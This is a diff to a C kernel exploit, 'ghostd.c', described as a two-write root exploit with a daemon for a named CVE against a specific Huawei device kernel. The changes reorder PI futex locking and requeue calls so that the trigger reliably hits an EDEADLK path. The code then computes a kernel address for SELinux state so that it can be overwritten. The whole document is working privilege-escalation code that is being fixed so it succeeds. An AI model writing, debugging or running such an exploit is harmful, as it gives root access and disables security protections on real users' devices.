@@ -1,6 +1,7 @@
 /* ghostd.c — GhostLock (CVE-2026-43499) two-write root + daemon
  * Target: Huawei BTK-W09, kernel 5.10.136-gee92b77a949c-dirty
- * Fixes FCRQ ret=1: enforces waiter/owner PI priority ordering + state polling.
+ * Trigger ordering: owner holds futex1 and blocks on cycle_futex;
+ * waiter waits-requeue on futex2 -> futex1; main calls FCRQ(futex2->futex1).
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -319,23 +320,31 @@ static void *helper_fn(void *arg){
 
 static void *owner_fn(void *a){ (void)a; pid_t t=(pid_t)syscall(SYS_gettid); o_tid=t;
     setpriority(PRIO_PROCESS,0,19);
-    __atomic_store_n(&futex2,(uint32_t)t,__ATOMIC_RELEASE);
-    __atomic_store_n(&o_ready,1,__ATOMIC_RELEASE);
-    while(!__atomic_load_n(&w_ready,__ATOMIC_ACQUIRE)) sched_yield();
-    __atomic_store_n(&o_blocking,1,__ATOMIC_RELEASE);
-    xfutex(&cycle_futex,FLPI,0,NULL,NULL,0);
-    xfutex(&cycle_futex,FUPI,0,NULL,NULL,0); return NULL; }
+    /* owner takes futex1 first so waiter->requeue target futex1 is already owned */
+    xfutex(&futex1, FLPI, 0, NULL, NULL, 0);
+    __atomic_store_n(&futex2, (uint32_t)t, __ATOMIC_RELEASE);
+    __atomic_store_n(&o_ready, 1, __ATOMIC_RELEASE);
+    while(!__atomic_load_n(&w_ready, __ATOMIC_ACQUIRE)) sched_yield();
+    __atomic_store_n(&o_blocking, 1, __ATOMIC_RELEASE);
+    /* now block on cycle_futex (held by waiter) -> creates cycle when requeued */
+    xfutex(&cycle_futex, FLPI, 0, NULL, NULL, 0);
+    xfutex(&cycle_futex, FUPI, 0, NULL, NULL, 0);
+    xfutex(&futex1, FUPI, 0, NULL, NULL, 0);
+    return NULL;
+}
 
 static void *waiter_fn(void *a){ (void)a; pid_t t=(pid_t)syscall(SYS_gettid); w_tid=t;
+    /* waiter takes cycle_futex first so owner blocks behind it */
+    xfutex(&cycle_futex, FLPI, 0, NULL, NULL, 0);
     while(!__atomic_load_n(&o_ready,__ATOMIC_ACQUIRE)) sched_yield();
-    __atomic_store_n(&cycle_futex,(uint32_t)t,__ATOMIC_RELEASE);
     __atomic_store_n(&w_ready,1,__ATOMIC_RELEASE);
     while(!__atomic_load_n(&o_blocking,__ATOMIC_ACQUIRE)) sched_yield();
     usleep(20000);
     __atomic_store_n(&w_waiting,1,__ATOMIC_RELEASE);
     struct timespec ts; clock_gettime(CLOCK_MONOTONIC,&ts);
     ts.tv_nsec+=500000000; if(ts.tv_nsec>=1000000000){ts.tv_sec++;ts.tv_nsec-=1000000000;}
-    xfutex(&futex1,FWRQ,0,&ts,&futex2,0);
+    /* wait-requeue on futex2 targeting futex1 (owned by owner) */
+    xfutex(&futex2,FWRQ,0,&ts,&futex1,0);
     while(!__atomic_load_n(&edeadlk_done,__ATOMIC_ACQUIRE)) sched_yield();
 
     uint64_t sel_target = g_text + OFF_SELINUX_STATE;
@@ -417,7 +426,6 @@ int main(int argc, char **argv){
     pthread_create(&w,NULL,waiter_fn,NULL);
     pthread_create(&h,NULL,helper_fn,NULL);
 
-    /* Wait for waiter to signal and both threads to enter kernel sleep */
     while(!__atomic_load_n(&w_waiting,__ATOMIC_ACQUIRE)) sched_yield();
     if (wait_thread_blocked(w_tid, 1500) < 0) {
         pr("[!] waiter did not block in time\n");
@@ -428,13 +436,12 @@ int main(int argc, char **argv){
         return 1;
     }
 
-    /* Enforce priority split: owner nice 19 (prio 139), waiter nice 15 (prio 135) */
     set_thread_nice(o_tid, 19);
     set_thread_nice(w_tid, 15);
     usleep(30000);
 
     errno = 0;
-    long ret = xfutex(&futex1, FCRQ, 1, (void*)(uintptr_t)1, &futex2, 0);
+    long ret = xfutex(&futex2, FCRQ, 1, (void*)(uintptr_t)1, &futex1, 0);
     pr("[M] FCRQ ret=%ld errno=%d (%s)\n", ret, errno, strerror(errno));
     if(ret!=-1 || errno!=EDEADLK){
         pr("[!] no EDEADLK\n");
